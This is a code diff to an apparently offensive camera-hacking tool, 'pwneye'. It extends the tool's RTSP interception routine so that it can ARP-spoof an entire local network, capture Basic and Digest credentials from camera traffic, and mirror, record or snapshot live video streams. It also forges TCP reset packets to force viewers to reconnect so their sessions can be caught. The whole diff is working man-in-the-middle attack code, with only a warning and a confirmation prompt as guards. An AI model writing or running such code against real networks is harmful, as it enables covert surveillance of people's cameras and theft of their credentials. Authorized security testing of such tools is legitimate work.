@@ -39,6 +39,7 @@ from pwneye.core.utils.ownership import chown_runtime_path, ensure_runtime_direc
 ONVIF_SCOPE_PREFIX = "onvif://www.onvif.org/"
 RTSP_CHANNEL_SELECT_PROMPT = "Select channel (CTRL-C to exit)"
 RTSP_OPEN_ALL_CHANNELS_OPTION = "Open all discovered channels in a dedicated client"
+INTERCEPT_SESSION_WATCHDOG_TIMEOUT = 5.0
 
 
 def _allow_open_all_channels(args: argparse.Namespace) -> bool:
@@ -411,9 +412,13 @@ def _initialize_environment(args: argparse.Namespace, tui: TUI) -> Result:
         or args.move is not None
     )
     if args.intercept:
-        if args.record is not None or args.snapshot is not None or not args.no_video:
+        if (
+            args.record is not None
+            or args.snapshot is not None
+            or (not args.only_creds and not args.no_video)
+        ):
             dependencies.append("ffmpeg")
-        if args.legacy and not args.no_video:
+        if not args.only_creds and args.legacy and not args.no_video:
             dependencies.append("ffplay")
     elif args.discover is None and not args.skip_rtsp and not onvif_only_action:
         dependencies = ["ffprobe"]
@@ -733,7 +738,8 @@ def _run_rtsp_interception(
     tui: TUI,
 ) -> ExitCode:
     """
-    Intercept live RTSP traffic via ARP spoofing and open viewable streams.
+    Intercept live RTSP traffic via ARP spoofing, capture credentials and/or
+    mirror active streams. Without -t, the whole local network is targeted.
     """
     from pwneye.core.network import arp as arpnet
     from pwneye.core.network import rtsp_mitm
@@ -744,10 +750,11 @@ def _run_rtsp_interception(
         tui.error("{reason}", reason=str(exc))
         return ExitCode.FAILURE
 
+    whole_network = args.target is None
     try:
-        camera_ip = arpnet.resolve_ipv4(args.target)
+        camera_ip = None if whole_network else arpnet.resolve_ipv4(args.target)
         viewer_ip = None if args.viewer == "*" else arpnet.resolve_ipv4(args.viewer)
-        if viewer_ip is not None and viewer_ip == camera_ip:
+        if not whole_network and viewer_ip is not None and viewer_ip == camera_ip:
             tui.error("The camera and viewer IP addresses must be different")
             return ExitCode.FAILURE
     except arpnet.ArpError as exc:
@@ -759,44 +766,80 @@ def _run_rtsp_interception(
     except arpnet.ArpError as exc:
         tui.error("{reason}", reason=str(exc))
         return ExitCode.FAILURE
-
-    camera_interface = arpnet.find_interface_for_ip(interfaces, camera_ip)
-    if camera_interface is None:
-        tui.error(
-            "The target {target} is not on-link on the selected interface(s)",
-            target=camera_ip,
-        )
+    if not interfaces:
+        tui.error("No usable IPv4 network interface was found for interception")
         return ExitCode.FAILURE
 
-    if viewer_ip is not None:
-        if arpnet.find_interface_for_ip([camera_interface], viewer_ip) is None:
+    if whole_network:
+        camera_interface = interfaces[0]
+        if viewer_ip is not None and arpnet.find_interface_for_ip(
+            interfaces, viewer_ip
+        ) is None:
             tui.error(
-                "The viewer {viewer} is not on the same subnet as the camera {camera}",
+                "The viewer {viewer} is not on-link on the selected interface(s)",
                 viewer=viewer_ip,
-                camera=camera_ip,
+            )
+            return ExitCode.FAILURE
+    else:
+        camera_interface = arpnet.find_interface_for_ip(interfaces, camera_ip)
+        if camera_interface is None:
+            tui.error(
+                "The target {target} is not on-link on the selected interface(s)",
+                target=camera_ip,
             )
             return ExitCode.FAILURE
 
+        if viewer_ip is not None:
+            if arpnet.find_interface_for_ip([camera_interface], viewer_ip) is None:
+                tui.error(
+                    "The viewer {viewer} is not on the same subnet as the camera {camera}",
+                    viewer=viewer_ip,
+                    camera=camera_ip,
+                )
+                return ExitCode.FAILURE
+
     gateway_ip = arpnet.default_gateway_ip()
-    excluded_ips = {camera_ip, *(item.ipv4 for item in interfaces)}
+    excluded_ips = {*(item.ipv4 for item in interfaces)}
+    if camera_ip is not None:
+        excluded_ips.add(camera_ip)
     if gateway_ip:
         excluded_ips.add(gateway_ip)
 
     viewer_label = viewer_ip if viewer_ip is not None else "*"
+    viewer_specified = bool(
+        getattr(args, "viewer_specified", args.viewer != "*")
+    )
+    if whole_network:
+        tui.warning(
+            "--target not specified, assuming the whole local network as target"
+        )
+    if args.viewer == "*" and not viewer_specified:
+        tui.warning(
+            "--viewer not specified, assuming all local hosts are viewers (watchers)"
+        )
     interface_names = ", ".join(interface.name for interface in interfaces)
     tui.warning(
         "RTSP interception manipulates ARP caches on the local network. "
         "Use it only against networks you are authorized to test"
     )
-    if not tui.confirm(
-        "Do you want to start RTSP interception on {interfaces} "
-        "(camera {camera}, viewer {viewer})?".format(
+    if whole_network:
+        confirmation = (
+            "Do you want to start RTSP interception on {interfaces} "
+            "(whole local network, viewer {viewer})?"
+        ).format(
+            interfaces=interface_names,
+            viewer=viewer_label,
+        )
+    else:
+        confirmation = (
+            "Do you want to start RTSP interception on {interfaces} "
+            "(camera {camera}, viewer {viewer})?"
+        ).format(
             interfaces=interface_names,
             camera=camera_ip,
             viewer=viewer_label,
-        ),
-        default=False,
-    ):
+        )
+    if not tui.confirm(confirmation, default=False):
         tui.info("RTSP interception aborted at user request")
         return ExitCode.USER_ABORT
 
@@ -806,12 +849,19 @@ def _run_rtsp_interception(
     forwarding_state = None
     interceptor = None
     locked_viewer = viewer_ip
-    credentials_attempt: RtspAttempt | None = None
     spoofing_started = False
     aux_sidecar_path: str | None = None
     announced_pairs: set[tuple[str, str]] = set()
     captured_seen: set[tuple[str, ...]] = set()
-    pending_kicks: dict[str, dict] = {}
+    mirrored_cameras: set[tuple[str, int]] = set()
+    mirror_closed_at: dict[tuple[str, int], float] = {}
+    pending_kicks: dict[tuple[str, str], dict] = {}
+    session_watchdog: dict[tuple[str, str], float] = {}
+    session_watchdog_attempts: dict[tuple[str, str], int] = {}
+    capture_enabled = not args.only_mirror
+    mirror_enabled = not args.only_creds
+    exit_on_success = bool(args.exit_on_success)
+    local_mac_set = {item.mac.lower() for item in interfaces}
 
     def on_new_host(host_ip: str, host_mac: str) -> None:
         host_macs[host_ip] = host_mac
@@ -835,19 +885,29 @@ def _run_rtsp_interception(
     def is_local_viewer(candidate: str) -> bool:
         if not candidate or candidate in excluded_ips:
             return False
+        if whole_network:
+            return any(
+                arpnet.find_interface_for_ip([item], candidate) is not None
+                for item in interfaces
+            )
         return arpnet.find_interface_for_ip([camera_interface], candidate) is not None
 
     def poisonable_hosts(hosts: dict[str, str]) -> dict[str, str]:
-        return {
-            ip: mac
-            for ip, mac in hosts.items()
-            if ip not in excluded_ips
-            and ip != camera_ip
-            and mac.lower() != camera_interface.mac.lower()
-        }
+        filtered: dict[str, str] = {}
+        for ip, mac in hosts.items():
+            if ip in excluded_ips:
+                continue
+            if camera_ip is not None and ip == camera_ip:
+                continue
+            if mac.lower() in local_mac_set:
+                continue
+            filtered[ip] = mac
+        return filtered
 
     def focus_on_viewer(selected_viewer: str, viewer_mac: str | None = None) -> bool:
         nonlocal locked_viewer
+        if whole_network:
+            return False
         if not selected_viewer or locked_viewer is not None or spoofer is None:
             return False
         if not is_local_viewer(selected_viewer):
@@ -883,9 +943,24 @@ def _run_rtsp_interception(
         locked_viewer = selected_viewer
         return True
 
+    def clear_pending_for_viewer(viewer: str) -> None:
+        for key in [item for item in pending_kicks if item[0] == viewer]:
+            pending_kicks.pop(key, None)
+
+    def cleanup_aux_sidecar() -> None:
+        nonlocal aux_sidecar_path
+        if aux_sidecar_path is None:
+            return
+        try:
+            Path(aux_sidecar_path).unlink(missing_ok=True)
+        except OSError:
+            pass
+        aux_sidecar_path = None
+
     try:
         interface = camera_interface
         discovered_hosts: dict[str, str] = {}
+        camera_mac: str | None = None
 
         def scan_hosts(timeout: float = 1.5) -> dict[str, str]:
             if not discovered_hosts:
@@ -908,10 +983,25 @@ def _run_rtsp_interception(
 
         spoofer = arpnet.ArpSpoofer(
             interfaces,
-            on_new_host=on_new_host if viewer_ip is None else None,
+            on_new_host=on_new_host if (whole_network or viewer_ip is None) else None,
         )
 
-        if viewer_ip is not None:
+        if whole_network:
+            tui.info("Scanning the local network for live hosts...")
+            try:
+                hosts = arpnet.discover_hosts(interface)
+            except arpnet.ArpError as exc:
+                tui.warning("{reason}", reason=str(exc))
+                hosts = {}
+            discovered_hosts.update(hosts)
+            host_macs.update(hosts)
+            entries = arpnet.build_network_entries(
+                interface,
+                poisonable_hosts(hosts),
+                excluded_ips=excluded_ips,
+            )
+            spoofer.set_entries(entries)
+        elif viewer_ip is not None:
             try:
                 camera_mac = resolve_host_mac(camera_ip)
                 viewer_mac = resolve_host_mac(viewer_ip)
@@ -963,7 +1053,15 @@ def _run_rtsp_interception(
         spoofer.start()
         spoofing_started = True
         try:
-            if viewer_ip is None:
+            if whole_network:
+                network_watcher = getattr(spoofer, "start_network_watcher", None)
+                if callable(network_watcher):
+                    network_watcher(
+                        interface,
+                        hosts=discovered_hosts,
+                        excluded_ips=excluded_ips,
+                    )
+            elif viewer_ip is None:
                 spoofer.start_watcher(
                     camera_ip,
                     camera_mac,
@@ -983,9 +1081,10 @@ def _run_rtsp_interception(
         interceptor = rtsp_mitm.RtspInterceptor(
             interface_names=[item.name for item in interfaces],
             camera_ip=camera_ip,
-            viewer_ip=locked_viewer,
-            local_subnet=camera_interface.subnet,
+            viewer_ip=None if whole_network else locked_viewer,
+            local_subnet=interface.subnet,
             ignored_ips=excluded_ips,
+            local_macs=[item.mac for item in interfaces],
             events=events,
         )
         try:
@@ -994,57 +1093,152 @@ def _run_rtsp_interception(
             tui.error("{reason}", reason=str(exc))
             return ExitCode.FAILURE
 
-        live_message = (
-            "ARP spoofing on {interfaces} - waiting for RTSP traffic "
-            "(CTRL-C to stop)...".format(interfaces=interface_names)
-        )
+        if whole_network:
+            live_message = (
+                "ARP spoofing on {interfaces} (whole local network) - "
+                "waiting for RTSP traffic (CTRL-C to stop)..."
+            ).format(interfaces=interface_names)
+        else:
+            live_message = (
+                "ARP spoofing on {interfaces} - waiting for RTSP traffic "
+                "(CTRL-C to stop)...".format(interfaces=interface_names)
+            )
         tui.start_live(live_message)
+
+        def stream_args_for(camera_label: str) -> argparse.Namespace:
+            if args.target:
+                return args
+            values = dict(vars(args))
+            values["target"] = camera_label or "local-network"
+            return argparse.Namespace(**values)
 
         def perform_kick(
             selected_viewer: str,
+            selected_camera: str,
             pending: dict,
             *,
             announce: bool,
         ) -> None:
+            key = (selected_viewer, selected_camera)
             if viewer_ip is not None and selected_viewer != viewer_ip:
-                pending_kicks.pop(selected_viewer, None)
+                pending_kicks.pop(key, None)
+                return
+            if not selected_camera:
+                pending_kicks.pop(key, None)
+                return
+            if not whole_network and camera_ip is not None and selected_camera != camera_ip:
+                pending_kicks.pop(key, None)
                 return
             if not is_local_viewer(selected_viewer):
-                pending_kicks.pop(selected_viewer, None)
+                pending_kicks.pop(key, None)
                 return
             viewer_mac = str(pending.get("mac") or "")
             if not viewer_mac:
-                pending_kicks.pop(selected_viewer, None)
+                pending_kicks.pop(key, None)
                 return
-            host_macs[selected_viewer] = viewer_mac
-            if viewer_ip is None and locked_viewer is None:
-                focus_on_viewer(selected_viewer, viewer_mac=viewer_mac)
-            force_disconnect = getattr(interceptor, "force_disconnect", None)
-            resets = (
-                force_disconnect(selected_viewer)
-                if callable(force_disconnect)
-                else []
+            camera_iface = (
+                arpnet.find_interface_for_ip(interfaces, selected_camera)
+                or interface
             )
+            target_camera_mac = host_macs.get(selected_camera)
+            if not target_camera_mac:
+                try:
+                    target_camera_mac = arpnet.resolve_mac(
+                        camera_iface, selected_camera
+                    )
+                except arpnet.ArpError as exc:
+                    tui.warning("{reason}", reason=str(exc))
+                    pending_kicks.pop(key, None)
+                    return
+            host_macs[selected_viewer] = viewer_mac
+            host_macs[selected_camera] = target_camera_mac
+            if not whole_network and viewer_ip is None and locked_viewer is None:
+                focus_on_viewer(selected_viewer, viewer_mac=viewer_mac)
+            media_transport = str(
+                pending.get("media_transport") or "tcp"
+            ).lower()
+            media_is_udp = media_transport == "udp"
+            force_disconnect = getattr(interceptor, "force_disconnect", None)
+            force_active = bool(pending.get("force_active"))
+            already_sent = bool(pending.get("sent_any"))
+            checker = getattr(interceptor, "handshake_in_progress", None)
+            if (
+                already_sent
+                and callable(checker)
+                and checker(selected_viewer)
+            ):
+                # A fresh handshake is already in progress after our reset.
+                pending_kicks.pop(key, None)
+                return
+            resets: list[dict] = []
+            if callable(force_disconnect):
+                if force_active and not already_sent:
+                    try:
+                        resets = force_disconnect(
+                            selected_viewer,
+                            relaxed=media_is_udp,
+                            ignore_active_handshake=True,
+                        )
+                    except TypeError:
+                        try:
+                            resets = force_disconnect(
+                                selected_viewer,
+                                relaxed=media_is_udp,
+                            )
+                        except TypeError:
+                            resets = force_disconnect(selected_viewer)
+                else:
+                    try:
+                        resets = force_disconnect(
+                            selected_viewer,
+                            relaxed=media_is_udp,
+                        )
+                    except TypeError:
+                        # Backward-compatible with tests/proxies using the old
+                        # single-argument interceptor API.
+                        resets = force_disconnect(selected_viewer)
             if not resets:
-                checker = getattr(interceptor, "handshake_in_progress", None)
                 in_progress = (
                     bool(checker(selected_viewer)) if callable(checker) else False
                 )
-                if not in_progress and announce:
+                if in_progress and (
+                    not force_active or already_sent
+                ):
+                    pending_kicks.pop(key, None)
+                    return
+                now = time.monotonic()
+                attempts = int(pending.get("attempts") or 0) + 1
+                pending["attempts"] = attempts
+                started_at = float(pending.get("started_at") or now)
+                wait_long = media_is_udp or force_active
+                if (
+                    wait_long
+                    and attempts < 120
+                    and now - started_at < 90.0
+                ):
+                    pending["next_at"] = now + 0.75
+                    if announce:
+                        tui.info(
+                            "Waiting for the RTSP TCP control connection of "
+                            "viewer {viewer} to reset the UDP session...",
+                            viewer=selected_viewer,
+                        )
+                    return
+                if announce or wait_long:
                     tui.warning(
                         "Unable to force viewer {viewer} to reconnect: "
                         "no active TCP flow found",
                         viewer=selected_viewer,
                     )
-                pending_kicks.pop(selected_viewer, None)
+                pending_kicks.pop(key, None)
                 return
             sent = 0
             for spec in resets:
                 src_ip = str(spec.get("src_ip") or "")
-                if src_ip == camera_ip:
+                if src_ip == selected_camera:
                     dst_mac = viewer_mac
                 elif src_ip == selected_viewer:
-                    dst_mac = camera_mac
+                    dst_mac = target_camera_mac
                 else:
                     continue
                 dst_ip = str(spec.get("dst_ip") or "")
@@ -1053,8 +1247,8 @@ def _run_rtsp_interception(
                 seq = int(spec.get("seq") or 0)
                 for _ in range(2):
                     if arpnet.send_tcp_reset(
-                        interface_name=interface.name,
-                        src_mac=interface.mac,
+                        interface_name=camera_iface.name,
+                        src_mac=camera_iface.mac,
                         dst_mac=dst_mac,
                         src_ip=src_ip,
                         dst_ip=dst_ip,
@@ -1064,9 +1258,9 @@ def _run_rtsp_interception(
                     ):
                         sent += 1
             pending["attempts"] = int(pending.get("attempts") or 0) + 1
-            pending["next_at"] = time.monotonic() + 0.75
+            sent_before = bool(pending.get("sent_any"))
             if sent:
-                if announce:
+                if announce or not sent_before:
                     tui.warning(
                         "Forcing viewer {viewer} to reconnect via TCP RST "
                         "({count} packets sent)...",
@@ -1079,20 +1273,102 @@ def _run_rtsp_interception(
                         viewer=selected_viewer,
                         attempt=pending["attempts"],
                     )
-            elif announce:
-                tui.warning(
-                    "Unable to force viewer {viewer} to reconnect: "
-                    "no active TCP flow found",
-                    viewer=selected_viewer,
-                )
-            if int(pending.get("attempts") or 0) >= 6:
-                pending_kicks.pop(selected_viewer, None)
+                pending["sent_any"] = True
+                reset_attempts = int(pending.get("reset_attempts") or 0) + 1
+                pending["reset_attempts"] = reset_attempts
+                if reset_attempts >= 4:
+                    pending_kicks.pop(key, None)
+                else:
+                    # Give the viewer time to reconnect; connect/session
+                    # events also cancel pending resets much sooner.
+                    pending["next_at"] = time.monotonic() + 2.0
+            else:
+                pending["next_at"] = time.monotonic() + 0.75
+                if announce:
+                    tui.warning(
+                        "Unable to force viewer {viewer} to reconnect: "
+                        "no active TCP flow found",
+                        viewer=selected_viewer,
+                    )
+                wait_long = media_is_udp or force_active
+                max_attempts = 120 if wait_long else 6
+                if int(pending.get("attempts") or 0) >= max_attempts:
+                    pending_kicks.pop(key, None)
 
         def process_pending_kicks() -> None:
             now = time.monotonic()
-            for viewer, pending in list(pending_kicks.items()):
+            for key, pending in list(pending_kicks.items()):
                 if now >= float(pending.get("next_at") or 0.0):
-                    perform_kick(viewer, pending, announce=False)
+                    perform_kick(key[0], key[1], pending, announce=False)
+
+        def process_session_watchdog() -> None:
+            if not args.force_reconnect or not mirror_enabled:
+                return
+            now = time.monotonic()
+            for key, started_at in list(session_watchdog.items()):
+                if now - started_at < INTERCEPT_SESSION_WATCHDOG_TIMEOUT:
+                    continue
+                selected_viewer, selected_camera = key
+                session_watchdog.pop(key, None)
+                if key in pending_kicks:
+                    continue
+                attempts = session_watchdog_attempts.get(key, 0)
+                if attempts >= 3:
+                    continue
+                if (
+                    not selected_viewer
+                    or not selected_camera
+                    or not is_local_viewer(selected_viewer)
+                    or (viewer_ip is not None and selected_viewer != viewer_ip)
+                    or (
+                        locked_viewer is not None
+                        and locked_viewer != selected_viewer
+                    )
+                    or (
+                        not whole_network
+                        and camera_ip is not None
+                        and selected_camera != camera_ip
+                    )
+                ):
+                    continue
+                try:
+                    viewer_iface = (
+                        arpnet.find_interface_for_ip(interfaces, selected_viewer)
+                        or interface
+                    )
+                    viewer_mac = host_macs.get(selected_viewer) or arpnet.resolve_mac(
+                        viewer_iface,
+                        selected_viewer,
+                    )
+                    host_macs[selected_viewer] = viewer_mac
+                except arpnet.ArpError as exc:
+                    tui.warning("{reason}", reason=str(exc))
+                    continue
+                session_watchdog_attempts[key] = attempts + 1
+                pending = {
+                    "mac": viewer_mac,
+                    "attempts": 0,
+                    "next_at": 0.0,
+                    "media_transport": "udp",
+                    "force_active": True,
+                    "started_at": now,
+                    "sent_any": False,
+                }
+                pending_kicks[key] = pending
+                tui.warning(
+                    "Observed RTSP session between {viewer} and {camera} but "
+                    "no media stream was captured; forcing viewer {viewer} to "
+                    "reconnect...",
+                    viewer=selected_viewer,
+                    camera=selected_camera,
+                )
+                perform_kick(
+                    selected_viewer,
+                    selected_camera,
+                    pending,
+                    announce=True,
+                )
+                return
 
         last_host_scan = time.monotonic()
         last_live_update = 0.0
@@ -1100,8 +1376,24 @@ def _run_rtsp_interception(
 
         while True:
             now = time.monotonic()
-            if (
-                viewer_ip is None
+            if whole_network and now - last_host_scan >= 2.0:
+                last_host_scan = now
+                try:
+                    hosts = arpnet.discover_hosts(interface, timeout=0.8)
+                except arpnet.ArpError:
+                    hosts = {}
+                if hosts:
+                    host_macs.update(hosts)
+                    discovered_hosts.update(hosts)
+                    entries = arpnet.build_network_entries(
+                        interface,
+                        poisonable_hosts(hosts),
+                        excluded_ips=excluded_ips,
+                    )
+                    spoofer.add_entries(entries)
+            elif (
+                not whole_network
+                and viewer_ip is None
                 and locked_viewer is None
                 and now - last_host_scan >= 2.0
             ):
@@ -1122,14 +1414,22 @@ def _run_rtsp_interception(
 
             if now - last_live_update >= 0.3:
                 last_live_update = now
-                prefix = (
-                    f"ARP spoofing on {interface_names} (viewer {locked_viewer or '*'}) - "
-                    f"{len(host_macs)} host(s), {session_count} RTSP session(s) detected "
-                    "- CTRL-C to stop..."
-                )
+                if whole_network:
+                    prefix = (
+                        f"ARP spoofing on {interface_names} (whole local network, "
+                        f"viewer {viewer_ip or '*'}) - {len(host_macs)} host(s), "
+                        f"{session_count} RTSP session(s) detected - CTRL-C to stop..."
+                    )
+                else:
+                    prefix = (
+                        f"ARP spoofing on {interface_names} (viewer {locked_viewer or '*'}) - "
+                        f"{len(host_macs)} host(s), {session_count} RTSP session(s) detected "
+                        "- CTRL-C to stop..."
+                    )
                 tui.update_live(prefix)
 
             process_pending_kicks()
+            process_session_watchdog()
 
             try:
                 event = events.get(timeout=0.2)
@@ -1142,9 +1442,13 @@ def _run_rtsp_interception(
             if event_type == "connect":
                 client_label = str(event.get("client_ip") or "")
                 if client_label:
-                    pending_kicks.pop(client_label, None)
+                    clear_pending_for_viewer(client_label)
+                    for watch_key in list(session_watchdog):
+                        if watch_key[0] == client_label:
+                            session_watchdog.pop(watch_key, None)
                 if (
-                    client_label
+                    not whole_network
+                    and client_label
                     and viewer_ip is None
                     and locked_viewer is None
                     and is_local_viewer(client_label)
@@ -1153,7 +1457,7 @@ def _run_rtsp_interception(
                 continue
             if event_type == "session":
                 client_label = str(event.get("client_ip") or "")
-                camera_label = str(event.get("camera_ip") or camera_ip)
+                camera_label = str(event.get("camera_ip") or camera_ip or "")
                 pair = (client_label, camera_label)
                 if pair not in announced_pairs:
                     announced_pairs.add(pair)
@@ -1164,122 +1468,171 @@ def _run_rtsp_interception(
                         camera=camera_label,
                     )
                 if client_label:
-                    pending_kicks.pop(client_label, None)
-                if viewer_ip is None and locked_viewer is None and client_label:
+                    clear_pending_for_viewer(client_label)
+                if (
+                    args.force_reconnect
+                    and mirror_enabled
+                    and client_label
+                    and camera_label
+                ):
+                    watch_key = (client_label, camera_label)
+                    if (
+                        watch_key not in session_watchdog
+                        and session_watchdog_attempts.get(watch_key, 0) < 3
+                    ):
+                        session_watchdog[watch_key] = time.monotonic()
+                if (
+                    not whole_network
+                    and viewer_ip is None
+                    and locked_viewer is None
+                    and client_label
+                ):
                     focus_on_viewer(client_label)
                 continue
             if event_type == "digest_captured":
-                if args.capture_creds:
-                    signature = (
-                        "digest",
-                        str(event.get("username", "")),
-                        str(event.get("realm", "")),
-                        str(event.get("nonce", "")),
-                    )
-                    if signature not in captured_seen:
-                        captured_seen.add(signature)
-                        tui.stop_live()
-                        _display_captured_credentials(event, tui)
-                        tui.start_live(live_message)
+                if not capture_enabled:
+                    continue
+                signature = (
+                    "digest",
+                    str(event.get("username", "")),
+                    str(event.get("realm", "")),
+                    str(event.get("nonce", "")),
+                )
+                if signature not in captured_seen:
+                    captured_seen.add(signature)
+                    tui.stop_live()
+                    _display_captured_credentials(event, tui)
+                    if exit_on_success:
+                        return ExitCode.SUCCESS
+                    tui.start_live(live_message)
                 continue
             if event_type == "warning":
                 tui.warning("{reason}", reason=str(event.get("message", "")))
                 if args.force_reconnect and event.get("midstream"):
                     selected_viewer = str(event.get("client_ip") or "")
+                    selected_camera = str(event.get("camera_ip") or camera_ip or "")
                     if (
                         not selected_viewer
+                        or not selected_camera
                         or not is_local_viewer(selected_viewer)
                         or (viewer_ip is not None and selected_viewer != viewer_ip)
                         or (
                             locked_viewer is not None
                             and locked_viewer != selected_viewer
                         )
+                        or (
+                            not whole_network
+                            and camera_ip is not None
+                            and selected_camera != camera_ip
+                        )
                     ):
                         continue
-                    if str(event.get("transport") or "") == "udp":
-                        tui.warning(
-                            "TCP RST is not applicable to UDP RTSP sessions"
-                        )
-                        continue
+                    media_transport = str(
+                        event.get("transport") or "tcp"
+                    ).lower()
+                    active_media = bool(event.get("active_media"))
                     checker = getattr(interceptor, "handshake_in_progress", None)
-                    if callable(checker) and checker(selected_viewer):
-                        pending_kicks.pop(selected_viewer, None)
+                    if (
+                        callable(checker)
+                        and not active_media
+                        and checker(selected_viewer)
+                    ):
+                        clear_pending_for_viewer(selected_viewer)
                         continue
                     try:
+                        viewer_iface = (
+                            arpnet.find_interface_for_ip(interfaces, selected_viewer)
+                            or interface
+                        )
                         viewer_mac = host_macs.get(selected_viewer) or arpnet.resolve_mac(
-                            camera_interface,
+                            viewer_iface,
                             selected_viewer,
                         )
                         host_macs[selected_viewer] = viewer_mac
                     except arpnet.ArpError as exc:
                         tui.warning("{reason}", reason=str(exc))
                         continue
-                    pending = pending_kicks.get(selected_viewer)
+                    key = (selected_viewer, selected_camera)
+                    pending = pending_kicks.get(key)
                     if pending is None:
                         pending = {
                             "mac": viewer_mac,
                             "attempts": 0,
                             "next_at": 0.0,
+                            "media_transport": media_transport,
+                            "force_active": active_media,
+                            "started_at": time.monotonic(),
+                            "sent_any": False,
                         }
-                        pending_kicks[selected_viewer] = pending
-                        perform_kick(selected_viewer, pending, announce=True)
+                        pending_kicks[key] = pending
+                        perform_kick(
+                            selected_viewer,
+                            selected_camera,
+                            pending,
+                            announce=True,
+                        )
                     else:
                         pending["mac"] = viewer_mac
+                        pending["force_active"] = bool(
+                            pending.get("force_active") or active_media
+                        )
                 continue
             if event_type == "credentials":
-                if args.mirror:
+                if not capture_enabled:
                     continue
-                if args.capture_creds:
-                    signature = (
-                        "basic",
-                        str(event.get("username", "")),
-                        str(event.get("password", "")),
-                    )
-                    if signature not in captured_seen:
-                        captured_seen.add(signature)
-                        tui.stop_live()
-                        _display_captured_credentials(event, tui)
-                        tui.start_live(live_message)
-                    continue
-                attempt = _intercepted_credentials_attempt(event, args)
-                source = str(event.get("source") or "unknown")
-                tui.info("Validating captured RTSP credentials...")
-                try:
-                    result = rtsp.probe_rtsp_url(attempt.url, timeout=args.timeout)
-                except Exception:
-                    result = None
-                if result is None or not result.stream_available:
-                    tui.warning("Captured RTSP credentials did not validate against the target")
-                    continue
-
-                tui.stop_live()
-                tui.success(
-                    "RTSP credentials recovered from {source} authentication",
-                    source=source,
+                signature = (
+                    "basic",
+                    str(event.get("username", "")),
+                    str(event.get("password", "")),
                 )
-                tui.success("Working RTSP stream discovered")
-                tui.block({
-                    "URL": attempt.url,
-                    "Protocol": attempt.protocol,
-                    "Username": attempt.username,
-                    "Password": attempt.password,
-                    "Status": f"{result.status_code} {result.reason}".strip(),
-                    "Auth": result.auth_scheme or "none",
-                })
-                credentials_attempt = attempt
-                break
+                if signature not in captured_seen:
+                    captured_seen.add(signature)
+                    tui.stop_live()
+                    _display_captured_credentials(event, tui)
+                    if exit_on_success:
+                        return ExitCode.SUCCESS
+                    tui.start_live(live_message)
+                continue
 
             if event_type == "stream":
-                if args.capture_creds:
+                if not mirror_enabled:
                     continue
-                pending_kicks.pop(str(event.get("viewer_ip") or ""), None)
-                if viewer_ip is None and locked_viewer is None:
-                    focus_on_viewer(str(event.get("viewer_ip") or ""))
+                selected_viewer = str(event.get("viewer_ip") or "")
+                camera_label = str(event.get("camera_ip") or camera_ip or "*")
+                session_watchdog.pop((selected_viewer, camera_label), None)
+                session_watchdog_attempts.pop((selected_viewer, camera_label), None)
+                camera_port = int(event.get("camera_port") or 554)
+                stream_key = (camera_label, camera_port)
+                emitted_at = float(event.get("emitted_at") or 0.0)
+                if stream_key in mirrored_cameras:
+                    closed_at = mirror_closed_at.get(stream_key)
+                    is_new_after_close = (
+                        emitted_at > 0.0
+                        and closed_at is not None
+                        and emitted_at > closed_at
+                    )
+                    if not is_new_after_close:
+                        clear_pending_for_viewer(selected_viewer)
+                        tui.info(
+                            "Ignoring duplicate intercepted stream from viewer {viewer} "
+                            "for camera {camera} (already mirroring this camera)",
+                            viewer=selected_viewer or "*",
+                            camera=camera_label,
+                        )
+                        continue
+                mirrored_cameras.add(stream_key)
+                clear_pending_for_viewer(selected_viewer)
+                if (
+                    not whole_network
+                    and viewer_ip is None
+                    and locked_viewer is None
+                ):
+                    focus_on_viewer(selected_viewer)
 
                 tui.stop_live()
                 tui.success("Working RTSP stream discovered")
                 tui.block({
-                    "Camera": camera_ip,
+                    "Camera": camera_label,
                     "Viewer": event.get("viewer_ip") or "*",
                     "Transport": event.get("transport") or "unknown",
                     "Codec": event.get("codec") or "unknown",
@@ -1288,7 +1641,7 @@ def _run_rtsp_interception(
 
                 sdp_path = str(event.get("sdp_path") or "")
                 attempt = RtspAttempt(
-                    host=camera_ip,
+                    host=camera_label,
                     port=int(event.get("camera_port") or 554),
                     path="/",
                     username="",
@@ -1297,6 +1650,7 @@ def _run_rtsp_interception(
                     url=sdp_path,
                     input_kind="sdp",
                 )
+                stream_args = stream_args_for(camera_label)
 
                 session_key = event.get("session_key")
 
@@ -1309,21 +1663,38 @@ def _run_rtsp_interception(
 
                 if args.no_video and args.record is None and args.snapshot is None:
                     tui.info("Skipping live preview due to --no-video")
-                    return ExitCode.SUCCESS
+                    mirror_closed_at[stream_key] = time.monotonic()
+                    if exit_on_success:
+                        return ExitCode.SUCCESS
+                    tui.start_live(live_message)
+                    continue
 
                 if args.record is not None and args.no_video:
                     record_attempt = _mirror_consumer_attempt(
                         attempt, interceptor, session_key, "record"
                     )
-                    _record_rtsp_stream(record_attempt, args, tui)
-                    return ExitCode.SUCCESS
+                    _record_rtsp_stream(
+                        record_attempt,
+                        stream_args,
+                        tui,
+                        propagate_interrupt=True,
+                    )
+                    mirror_closed_at[stream_key] = time.monotonic()
+                    if exit_on_success:
+                        return ExitCode.SUCCESS
+                    tui.start_live(live_message)
+                    continue
 
                 if args.snapshot is not None and args.no_video:
                     snapshot_attempt = _mirror_consumer_attempt(
                         attempt, interceptor, session_key, "snapshot"
                     )
-                    _capture_rtsp_snapshot(snapshot_attempt, args, tui)
-                    return ExitCode.SUCCESS
+                    _capture_rtsp_snapshot(snapshot_attempt, stream_args, tui)
+                    mirror_closed_at[stream_key] = time.monotonic()
+                    if exit_on_success:
+                        return ExitCode.SUCCESS
+                    tui.start_live(live_message)
+                    continue
 
                 if args.record is not None and not args.no_video:
                     sources, aux_sidecar_path = _prepare_mirror_aux_sources(
@@ -1337,19 +1708,25 @@ def _run_rtsp_interception(
                         recording_attempt = replace(attempt, url=sources["record"])
                     _preview_and_record_rtsp_stream(
                         attempt,
-                        args,
+                        stream_args,
                         tui,
                         onvif_credentials=None,
                         recording_attempt=recording_attempt,
                         on_viewer_ready=activate_mirror_viewer,
+                        propagate_interrupt=True,
                     )
-                    return ExitCode.SUCCESS
+                    cleanup_aux_sidecar()
+                    mirror_closed_at[stream_key] = time.monotonic()
+                    if exit_on_success:
+                        return ExitCode.SUCCESS
+                    tui.start_live(live_message)
+                    continue
 
                 if args.snapshot is not None and not args.no_video:
                     snapshot_attempt = _mirror_consumer_attempt(
                         attempt, interceptor, session_key, "snapshot"
                     )
-                    _capture_rtsp_snapshot(snapshot_attempt, args, tui)
+                    _capture_rtsp_snapshot(snapshot_attempt, stream_args, tui)
 
                 _sources, aux_sidecar_path = _prepare_mirror_aux_sources(
                     interceptor,
